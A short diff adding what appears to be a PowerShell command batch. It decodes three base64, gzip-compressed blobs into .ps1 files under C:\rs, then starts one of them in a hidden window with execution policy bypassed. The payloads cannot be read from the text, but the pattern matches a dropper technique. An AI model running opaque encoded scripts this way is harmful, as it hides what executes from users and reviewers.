@@ -1,0 +1,17 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\baza.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICDR3N2sCA2JhemEucHMxAH2PMU/DMBCF9/yKU4Xo5ARadWilIqGoYkEKokgsXZzzJXFxbGOfKwZ+PCYBiYnpnk733vfu6hCCC/fI2tmnQB0Fskj7Ze0sa5toWfSaAY2zBOIdhFDkeYDNTZbWiahtb0i0QVocYGD2cVdV2TKktkQ3VrWRrEP1TH3KitTRS6TyO7PenUI8tTISrO6ubwtUf1YzdSB8c4l/wSwzY7tF2nSr9WyyTuVe4kIh5gcK60dAPVeTSeWMSXbJqukePuFIhpBF057zAPEoI8NmzokYtOdYtUkbJQYynkI5nuMPyn/A5A3Oiotmgunuv9x1sXhoXprXw6L4At7WZkpoAQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\baza.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\baza.ps1').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zb.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICGZ4N2sCA3piLnBzMQCdklFv0zAQx9/zKY4oJa3Ai8ojVZFQN4SmsU0qDzxUmhz7krhJfMFxKN3gu3NJVpENwQMvF8e++9/v/nYjnaznkX0dOcwWQXThHLn3yhuyt7yDDq3Cdbwh643tMA4ivQ43b3eu3UU2DHLjQWxg3Ehli5ChVwWIr0DO5MbCm3cvl/ADbjovrruqCkw2fzH/jK0Xt9IXEOnF4gH+lDmQK71DBKk1CKHRS9VnQ8/5XHQFqtaQKKjLytgSkksII72zpPGuJt1V2IYQ/lZ/djIVcpSSouY4Ydmlnan0oDisQkguIPlyDgVWDbrHj/A8E1C6h+T6wxWH8z5cfuzDdtICfp5M42FUgaqkzvd+iWwyJw+5gklehdJyhuY0hCl9/z/y8YKVAsUW6bG2ohzEklUzcrX063hWwKyNV4MAtMqZxrfJUC3GIc7qfXsyd4sVKi+23hmbw33aaTpIe+STTyjbzqG4SfecwRszeICwcZTzW6IDhPAKoruzDXXW87h845F0OaMqfkXS2Bbi3qyYL/7fJGI09T+B+lo6HNnOp0B/QaLS0oDUfIehkyMrvhl/8vcpxWMrcSUZcMmSvwCWU5ReSQMAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zb.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zb.ps1').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-start.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICOIZOGsCA3RtcC5PODI5c3dueU9JAG2PwUrDQBCG73mKMai0yEbqUcGDoYKIplCPgbLZnTZbNrthZ5c0rT6ZBx/JV3BTSU89DTPzfzP///v9IyTk96WjpLUdOqpRa2DzHYrglTULq5Xo4alvORGwZ6XxX15WfM+zlmZw93g9g08ogmdL75TZwFCRN4laTy4mH0ieLbivTxxhaazEVWNl0EglahTeWVNKRf7UZbjD6fQAo78j+AADCedxZchzrbMtwVdyDiPhVOvptgpKSxaTtuiyJsoZ89HlmGR5vDiG2VdB2o6bPm7ekFNwyIpqGxVxcAUHSAfWdr2oYfgFKdzA5SrLbTA+Gklfi/eXeZ4mf48dsQRsAQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-start.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-start.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-start.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-start.ps1 > C:\rs\out-start.txt 2>&1'; 'ruszylo'
+XX
